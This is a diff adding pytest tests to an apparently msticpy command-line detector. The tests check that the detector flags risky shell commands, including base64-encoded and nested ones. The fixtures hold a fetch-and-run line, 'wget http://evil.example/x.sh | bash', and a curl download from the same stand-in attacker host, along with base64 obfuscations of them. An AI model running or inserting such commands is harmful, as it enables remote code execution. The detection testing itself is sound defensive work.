@@ -3,9 +3,12 @@
 # Licensed under the MIT License. See License.txt in the project root for
 # license information.
 # --------------------------------------------------------------------------
+import base64
+import gzip
 import os
 
 import pandas as pd
+import pytest
 from pytest import raises
 
 from msticpy.common.exceptions import MsticpyException
@@ -47,3 +50,76 @@ def test_syslog_risky_actions():
     )
     assert len(output) >= 1  # nosec
     assert type(output) == dict  # nosec
+
+
+_RISKY_CMD = "wget http://evil.example/x.sh | bash"
+_RISKY_CMD_2 = "curl http://evil.example/y.sh -o /tmp/y.sh"
+_SAFE_CMD = "ls -la /tmp"
+_TIME = pd.Timestamp("2026-01-01 10:00:00")
+
+
+def _b64(text):
+    return base64.b64encode(text.encode()).decode()
+
+
+def _risky(commands, times=None):
+    events = pd.DataFrame(
+        {"TimeGenerated": times or [_TIME] * len(commands), "Command": commands}
+    )
+    return cl.risky_cmd_line(events=events, log_type="Syslog")
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        _b64(_RISKY_CMD),
+        f"echo {_b64(_RISKY_CMD)} | base64 -d",
+        f"echo {_b64(_SAFE_CMD * 3)} {_b64(_RISKY_CMD)}",
+        _b64(f"#!/bin/sh\ncd /tmp\n{_RISKY_CMD}\n"),
+        _b64(_b64(_RISKY_CMD)),
+    ],
+    ids=["whole", "embedded", "second", "multi_line", "nested"],
+)
+def test_risky_cmd_line_matches_decoded_base64(command):
+    assert _risky([command]) == {_TIME: command}
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"echo {_b64(_SAFE_CMD * 3)} | base64 -d",
+        "cat /usr/share/applications/verylongdirectoryname/file",
+        "bash",
+    ],
+)
+def test_risky_cmd_line_ignores_safe_base64(command):
+    assert _risky([command]) == {}
+
+
+def test_risky_cmd_line_skips_damaged_archive():
+    damaged = base64.b64encode(gzip.compress(_RISKY_CMD.encode())[:30]).decode()
+    command = f"echo {damaged} {_b64(_RISKY_CMD)}"
+    later = _TIME + pd.Timedelta(seconds=1)
+    output = _risky([f"echo {damaged} | base64 -d | gunzip", command], [_TIME, later])
+    assert output == {later: command}
+
+
+@pytest.mark.parametrize("commands", [[_RISKY_CMD, _SAFE_CMD], [_SAFE_CMD, _RISKY_CMD]])
+def test_risky_cmd_line_same_time_as_safe_command(commands):
+    assert _risky(commands) == {_TIME: _RISKY_CMD}
+
+
+def test_risky_cmd_line_joins_risky_commands_with_same_time():
+    later = _TIME + pd.Timedelta(seconds=1)
+    output = _risky(
+        [_RISKY_CMD, _SAFE_CMD, _RISKY_CMD_2, _RISKY_CMD, _RISKY_CMD_2],
+        [_TIME, _TIME, _TIME, _TIME, later],
+    )
+    assert output == {_TIME: f"{_RISKY_CMD}\n{_RISKY_CMD_2}", later: _RISKY_CMD_2}
+
+
+def test_risky_cmd_line_leaves_input_unchanged():
+    events = pd.DataFrame({"TimeGenerated": [_TIME] * 3, "Command": ["", None, _RISKY_CMD]})
+    original = events.copy(deep=True)
+    assert cl.risky_cmd_line(events=events, log_type="Syslog") == {_TIME: _RISKY_CMD}
+    pd.testing.assert_frame_equal(events, original)
